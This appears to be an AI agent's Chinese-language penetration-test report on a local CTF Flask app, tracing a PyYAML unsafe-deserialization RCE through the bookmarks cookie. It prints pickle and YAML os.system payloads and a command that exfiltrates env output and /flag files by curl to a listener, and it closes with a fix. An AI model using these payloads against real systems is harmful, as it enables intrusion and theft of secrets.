@@ -1,0 +1,110 @@
+# 目标 http://127.0.0.1:32864 渗透测试执行报告
+
+## 1. 任务背景与总体计划
+
+### 1.1 用户原始需求
+
+用户要求对 http://127.0.0.1:32864/ 进行渗透测试并获取 flag。题面附带两条提示：
+
+- "some application stores serialized objects inside cookies"（应用在 cookie 中存储序列化对象）
+- "env the key"（密钥可能与环境变量或可泄露的配置信息相关）
+
+交付标准：获取 flag 原文，并对每条已确认的安全风险逐实例调用 cybersecurity-risk 工具留档。
+
+### 1.2 执行计划
+
+任务通过 request_plan_and_execution 生成任务树后按以下路径执行：
+
+1. HTTP 交互侦查与 Cookie 载体分析（含 Set-Cookie 行为对比、/list/ 400 成因判定、框架指纹交叉印证）
+2. 加密密钥溯源（沿 "env the key" 提示排查配置暴露、默认密钥、报错回显三条线）
+3. bookmarks cookie 反序列化 RCE 验证（pickle 注入优先，SSRF/SSTI 为辅）
+4. 新攻击面探索与 flag 提取
+5. 漏洞留档与结果汇总
+
+## 2. 各子任务执行过程与结果
+
+### 2.1 HTTP 交互侦查与 Cookie 载体分析（任务 1-1）
+
+simple_crawler 初步爬取发现 7 个 URL：/、/about、/add、/list、/list/、/static/css/bootstrap.min.css、/static/css/style.css。随后对功能路径执行三组对照（无 cookie 首次请求、携带 cookie 二次请求、重复请求）：
+
+- 仅 /list 下发 Set-Cookie：`bookmarks=W10K; user=<32位hex>`；/ 为 302 重定向至 /list，/about、/add 均无 Set-Cookie。
+- bookmarks=W10K 经 base64 解码为字节 5B 5D 0A（"[]\n"），为 JSON 数组紧凑序列化；非 Java 原生序列化（无 0xACED 魔数）、非 PHP serialize、非 Shiro AES 结构。
+- 携带原始 cookie 回放 /list 返回 200 OK，服务端按 cookie 状态渲染且不再重置，确认 bookmarks 为客户端可控的序列化状态载体。
+
+/list/ 的 400 Bad Request 成因判定：追加查询参数后转为 404 NOT FOUND，判定为路由形式问题（服务端仅注册 /list，无尾斜杠变体），无进一步探测价值。
+
+框架指纹交叉印证：404/400 报错页为 Flask 风格，响应头 Powered-By: Flask，前置 Server: Apache/2.4.67 (Debian) 反向代理；篡改 user cookie 后服务端不校验完整性，bookmarks 为唯一可控状态入口。
+
+### 2.2 加密密钥溯源（任务 1-2）
+
+沿 "env the key" 提示从三条线排查：
+
+- 配置暴露线：/env、/.env、/debug、/console、/config、/actuator/env 全部 404，无直接密钥泄露（否定结论）。
+- 服务端行为线：构造 base64(JSON) 值 `W3sibmFtZSI6InRlc3QxIiwidXJsIjoiaHR0cDovL2V4YW1wbGUuY29tIn1dCg==` 请求 /list，服务端接受并直接渲染注入的书签（页面出现 test1 / http://example.com / delete?name=test1），确认 /list 为完全客户端可控的反序列化入口。
+- 畸形值探测线：截断 JSON 注入后服务端仍 200 OK 并重置为 W10K，无报错回显。
+
+POST /add 提交书签返回 302，但服务端不通过 Set-Cookie 下发 bookmarks 真实样本，cookie 值仅由客户端构造。"env the key" 在本阶段未命中直接密钥候选。
+
+### 2.3 反序列化 RCE 验证（任务 1-3）
+
+以时间基线法验证（合法 JSON cookie 基线约 4ms，延迟证据阈值 sleep >= 3s）：
+
+- pickle 线：5 类 payload（pickle 字典样本、合法结构 pickle、os.system(sleep 5)、subprocess.getoutput(env)、builtins.eval(__import__ os.popen env)）注入 bookmarks 后均在 4-7ms 内返回 500，无延迟、无执行信号，pickle 假设否定。
+- SSTI 线：name/url 字段的 Jinja2 模板注入 payload 被服务端转义原样渲染，否定。
+- SSRF 线：file:///proc/self/environ 书签仅被渲染为 href，未发起服务端抓取；本地监听器无回连记录，否定。
+
+本阶段确认风险并留档：bookmarks cookie 客户端可控且无签名校验的反序列化状态入口（cybersecurity-risk，insecure-deserialization，middle）。/delete?name=pwn 探测：无/缺 bookmarks cookie 时返回 500，依赖 cookie 状态解析，无报错回显。
+
+### 2.4 新攻击面探索与 flag 提取（任务 1-4）
+
+关键转折：bookmarks 初始值 W10K（"[]\n"）同时是合法 YAML 文档。基于服务端"JSON 可解析、pickle 即 500"的观测，形成新假设：服务端使用 PyYAML yaml.load（非 safe_load）反序列化。
+
+验证过程：
+
+1. 生成 YAML payload `!!python/object/apply:os.system ["sleep 5"]`，base64 编码后注入 bookmarks cookie 请求 /list，服务端响应延迟 5.02s（基线约 4ms），返回 500，确认无认证 RCE。
+2. 生成 env 外带 payload，目标先指向本机回环 127.0.0.1:57631 监听器，未命中。排查确认目标为 Docker 容器（172.19.0.2），其回环地址与宿主机隔离。
+3. 监听器改绑 0.0.0.0 后，payload 改打容器网关 172.19.0.1:57631，`(env; cat /flag* 2>/dev/null; ls /)` 经 curl POST 外带成功，监听器日志 /tmp/exfil.log 读出环境变量 `FLAG=flag{ed791869-404b-453f-bf8e-86a09040af65}` 及容器根目录列表。
+4. 复现验证：携带同一 exfil cookie 重放 /list 后，grep 统计 /tmp/exfil.log 中 FLAG= 记录数为 2，flag 可重复读取。
+
+Flag 原文：
+
+```
+flag{ed791869-404b-453f-bf8e-86a09040af65}
+```
+
+读取途径：容器环境变量 FLAG，经 bookmarks cookie 的 PyYAML 不安全反序列化 RCE 外带至 172.19.0.1:57631。本阶段调用 cybersecurity-risk 留档高危风险：bookmarks cookie PyYAML 不安全反序列化 RCE（/list，sleep 时间侧信道 + env/flag 外带双重证实，证据文件 /tmp/exfil.log 与请求响应对已归档）。
+
+### 2.5 漏洞留档与结果汇总（任务 1-5）
+
+已确认风险共 2 条，均已通过 cybersecurity-risk 留档：
+
+| 编号 | 风险 | 严重度 | 类型 | 位置 |
+|---|---|---|---|---|
+| 1 | bookmarks cookie PyYAML 不安全反序列化 RCE | high | rce | /list |
+| 2 | bookmarks cookie 客户端可控、无签名校验的反序列化状态入口 | middle | insecure-deserialization | /list |
+
+被证伪的假设（否定结论，均已一手验证对照并落档）：
+
+- pickle 反序列化：5 类 payload 毫秒级 500，无延迟与执行信号。
+- SSTI：书签字段模板注入被 Jinja2 转义原样渲染。
+- SSRF：file:// 与 http:// 回环变体均无服务端抓取与回连。
+- 配置暴露：/env、/.env、/debug、/console、/config、/actuator/env 全部 404。
+- /list/ 400：路由形式问题，带参转 404，无探测价值。
+- user cookie 非认证载体：服务端不校验其完整性。
+
+"env the key" 语义澄清：密钥与 flag 均位于容器环境变量，并非通过泄露的配置文件获得；提示指向的攻击终点是利用 RCE 读取环境变量。
+
+## 3. 关键证据文件
+
+- /tmp/exfil.log：监听器接收的 env 输出，含 FLAG 条目（读取 2 次均命中）。
+- /home/djx/yakit-projects/temp/http-request-459767727.txt 与 http-response-2332374022.txt：yaml sleep payload 注入的原始请求响应对（RCE 时间侧信道证据）。
+- /home/djx/yakit-projects/temp/ 目录下 http-request-*.txt / http-response-*.txt：各阶段探索请求响应原件。
+- 工作区任务目录 task_1-1-1 至 task_1-5 下的 result_summary.txt / timeline_diff.txt / tool_calls：各子任务的完整执行明细。
+
+## 4. 结论
+
+本次渗透测试完整达成目标。核心漏洞链为：无认证攻击者可完全控制 bookmarks cookie，服务端经 PyYAML yaml.load（非 safe_load）对其进行不安全反序列化，通过 `!!python/object/apply:os.system` YAML 标签实现无认证远程代码执行，进而读取容器环境变量（含 FLAG）与文件系统。
+
+已交付：flag 原文 `flag{ed791869-404b-453f-bf8e-86a09040af65}`（复现验证 2 次通过）；2 条已确认风险已逐条通过 cybersecurity-risk 留档；全部否定结论均附一手验证证据。
+
+修复建议：服务端应将 yaml.load 替换为 yaml.safe_load，禁止在反序列化入口接受 Python 对象标签，并避免在客户端可控的 cookie 中存储可被服务端直接反序列化的原始状态数据。
